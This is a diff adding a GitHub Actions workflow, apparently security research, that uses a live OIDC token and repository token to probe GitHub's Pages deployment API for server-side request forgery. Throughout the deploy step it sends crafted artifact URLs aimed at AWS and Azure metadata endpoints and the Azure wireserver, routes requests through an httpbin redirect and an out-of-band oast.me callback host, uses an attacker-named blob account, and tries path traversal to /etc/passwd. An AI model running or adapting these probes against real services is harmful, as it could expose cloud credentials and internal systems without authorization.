@@ -1,0 +1,174 @@
+name: ssrf-probe-v3
+on: workflow_dispatch
+permissions:
+  pages: write
+  id-token: write
+  contents: read
+  actions: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    outputs:
+      artifact_id: ${{ steps.info.outputs.artifact_id }}
+      real_url: ${{ steps.info.outputs.real_url }}
+      blob_host: ${{ steps.info.outputs.blob_host }}
+    steps:
+      - uses: actions/checkout@v4
+      - name: Create pages content
+        run: |
+          mkdir -p _site
+          echo '<h1>SSRF Probe v3</h1>' > _site/index.html
+      - uses: actions/upload-pages-artifact@v3
+      - name: Get artifact info
+        id: info
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          ARTIFACTS=$(curl -sS -H "Authorization: token $GH_TOKEN" \
+            "https://api.github.com/repos/${{ github.repository }}/actions/runs/${{ github.run_id }}/artifacts")
+          ART_ID=$(echo "$ARTIFACTS" | jq -r '.artifacts[] | select(.name=="github-pages") | .id')
+          echo "artifact_id=$ART_ID" >> "$GITHUB_OUTPUT"
+          echo "Artifact ID: $ART_ID"
+
+          REAL_URL=$(curl -sS -w '%{redirect_url}' -o /dev/null -H "Authorization: token $GH_TOKEN" \
+            "https://api.github.com/repos/${{ github.repository }}/actions/artifacts/$ART_ID/zip")
+          echo "real_url=$REAL_URL" >> "$GITHUB_OUTPUT"
+          echo "Real URL: $REAL_URL"
+
+          BLOB_HOST=$(echo "$REAL_URL" | grep -oP 'https://[^/]+')
+          echo "blob_host=$BLOB_HOST" >> "$GITHUB_OUTPUT"
+          echo "Blob host: $BLOB_HOST"
+
+  deploy:
+    needs: build
+    runs-on: ubuntu-latest
+    environment:
+      name: github-pages
+    steps:
+      - name: SSRF probes with real artifact context
+        env:
+          GH_TOKEN: ${{ github.token }}
+          ART_ID: ${{ needs.build.outputs.artifact_id }}
+          REAL_URL: ${{ needs.build.outputs.real_url }}
+          BLOB_HOST: ${{ needs.build.outputs.blob_host }}
+        run: |
+          set -o pipefail
+
+          # Get OIDC token
+          OIDC=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL" | jq -r '.value // empty')
+          if [ -z "$OIDC" ]; then
+            echo "FATAL: no OIDC token"
+            exit 1
+          fi
+          echo "OIDC obtained (${#OIDC} chars)"
+
+          SHA="${{ github.sha }}"
+          REPO="${{ github.repository }}"
+          TOKEN="$GH_TOKEN"
+          RUN_ID="${{ github.run_id }}"
+          INTERACT="dc8td2phkp3lap2clf5g89nhmkkswxzof.oast.me"
+
+          echo "Artifact ID: $ART_ID"
+          echo "Real URL prefix: $(echo "$REAL_URL" | head -c 120)..."
+          echo "Blob host: $BLOB_HOST"
+
+          deploy_test() {
+            local label="$1"
+            local url="$2"
+            echo ""
+            echo "::group::$label"
+            echo "artifact_url=$url"
+            PAYLOAD=$(jq -nc --arg u "$url" --arg s "$SHA" --arg o "$OIDC" \
+              '{artifact_url:$u, pages_build_version:$s, oidc_token:$o, environment:"github-pages"}')
+            CODE=$(curl -sS -o /tmp/r.json -w '%{http_code}' \
+              -X POST "https://api.github.com/repos/$REPO/pages/deployments" \
+              -H "Authorization: token $TOKEN" \
+              -H "Content-Type: application/json" \
+              -d "$PAYLOAD")
+            echo "HTTP $CODE"
+            jq . /tmp/r.json 2>/dev/null || cat /tmp/r.json
+            echo "::endgroup::"
+            MSG=$(jq -r '.message // .status_url // "?"' /tmp/r.json 2>/dev/null || echo "?")
+            printf 'RESULT | %-30s | %s | %s\n' "$label" "$CODE" "$MSG"
+            sleep 2
+          }
+
+          echo "================================================"
+          echo "SSRF PROBE V3 — $(date -u)"
+          echo "================================================"
+
+          # --- Phase A: Does the REAL artifact URL pass validation? ---
+          deploy_test "REAL-BLOB-URL" "$REAL_URL"
+
+          # --- Phase B: Use artifact_id as the positive control ---
+          echo ""
+          echo "::group::CONTROL-REAL-ARTID"
+          PAYLOAD=$(jq -nc --argjson id "$ART_ID" --arg s "$SHA" --arg o "$OIDC" \
+            '{artifact_id:($id|tonumber),pages_build_version:$s,oidc_token:$o,environment:"github-pages"}')
+          CODE=$(curl -sS -o /tmp/r.json -w '%{http_code}' \
+            -X POST "https://api.github.com/repos/$REPO/pages/deployments" \
+            -H "Authorization: token $TOKEN" \
+            -H "Content-Type: application/json" \
+            -d "$PAYLOAD")
+          echo "HTTP $CODE"
+          jq . /tmp/r.json 2>/dev/null || cat /tmp/r.json
+          echo "::endgroup::"
+          printf 'RESULT | %-30s | %s\n' "CONTROL-ARTID" "$CODE"
+          sleep 2
+
+          # --- Phase C: Blob host variations ---
+          # Same host pattern, different account name
+          deploy_test "BLOB-DIFF-ACCT" "https://attacker.blob.core.windows.net/actions-results/test/artifacts/test.zip"
+          # Same host but our OOB server as subdomain
+          deploy_test "BLOB-OOB-SUB" "https://t-blob.$INTERACT.blob.core.windows.net/actions-results/test.zip"
+          # Blob host with SSRF targets
+          deploy_test "BLOB-AT-IMDS" "$BLOB_HOST@169.254.169.254/"
+          deploy_test "BLOB-REDIR-IMDS" "https://httpbin.org/redirect-to?url=http%3A%2F%2F169.254.169.254%2F&status_code=302"
+
+          # --- Phase D: Try different blob storage hostnames ---
+          deploy_test "BLOB-PROD-10" "https://productionresultssa10.blob.core.windows.net/actions-results/test.zip"
+          deploy_test "BLOB-PROD-01" "https://productionresultssa01.blob.core.windows.net/actions-results/test.zip"
+
+          # --- Phase E: Path manipulation on the real blob URL ---
+          # Strip the SAS token (unsigned)
+          REAL_URL_NO_SAS=$(echo "$REAL_URL" | cut -d'?' -f1)
+          deploy_test "BLOB-NO-SAS" "$REAL_URL_NO_SAS"
+          # Path traversal on the blob path
+          deploy_test "BLOB-TRAVERSAL" "$BLOB_HOST/actions-results/../../../etc/passwd"
+
+          # --- Phase F: Try GitHub API download URL directly ---
+          deploy_test "API-DL-URL" "https://api.github.com/repos/$REPO/actions/artifacts/$ART_ID/zip"
+          deploy_test "GH-DL-URL" "https://github.com/$REPO/actions/runs/$RUN_ID/artifacts/$ART_ID"
+
+          # --- Phase G: Azure-style SSRF via blob URL ---
+          # Azure IMDS (different from AWS)
+          deploy_test "AZURE-IMDS" "http://169.254.169.254/metadata/instance?api-version=2021-02-01"
+          # Azure wireserver
+          deploy_test "AZURE-WIRE" "http://168.63.129.16/"
+
+          # --- Phase H: OOB tests with blob-like patterns ---
+          deploy_test "OOB-BLOB-FAKE" "https://productionresultssa31.$INTERACT/actions-results/test.zip"
+          deploy_test "OOB-BLOB-REAL-PATH" "$BLOB_HOST/actions-results/ssrf.$INTERACT/test.zip"
+
+          # --- Phase I: Double-check - both artifact_url AND artifact_id ---
+          deploy_test "BOTH-URL-AND-ID" "$(jq -nc --argjson id "$ART_ID" --arg u "http://169.254.169.254/" --arg s "$SHA" --arg o "$OIDC" \
+            '{artifact_id:($id|tonumber),artifact_url:$u,pages_build_version:$s,oidc_token:$o,environment:"github-pages"}')"
+          # Actually this needs to be handled differently since deploy_test expects a URL
+          echo ""
+          echo "::group::BOTH-FIELDS"
+          PAYLOAD=$(jq -nc --argjson id "$ART_ID" --arg u "http://169.254.169.254/" --arg s "$SHA" --arg o "$OIDC" \
+            '{artifact_id:($id|tonumber),artifact_url:$u,pages_build_version:$s,oidc_token:$o,environment:"github-pages"}')
+          echo "payload=$PAYLOAD"
+          CODE=$(curl -sS -o /tmp/r.json -w '%{http_code}' \
+            -X POST "https://api.github.com/repos/$REPO/pages/deployments" \
+            -H "Authorization: token $TOKEN" \
+            -H "Content-Type: application/json" \
+            -d "$PAYLOAD")
+          echo "HTTP $CODE"
+          jq . /tmp/r.json 2>/dev/null || cat /tmp/r.json
+          echo "::endgroup::"
+          printf 'RESULT | %-30s | %s\n' "BOTH-FIELDS" "$CODE"
+
+          echo ""
+          echo "=== ALL V3 PROBES COMPLETE ==="
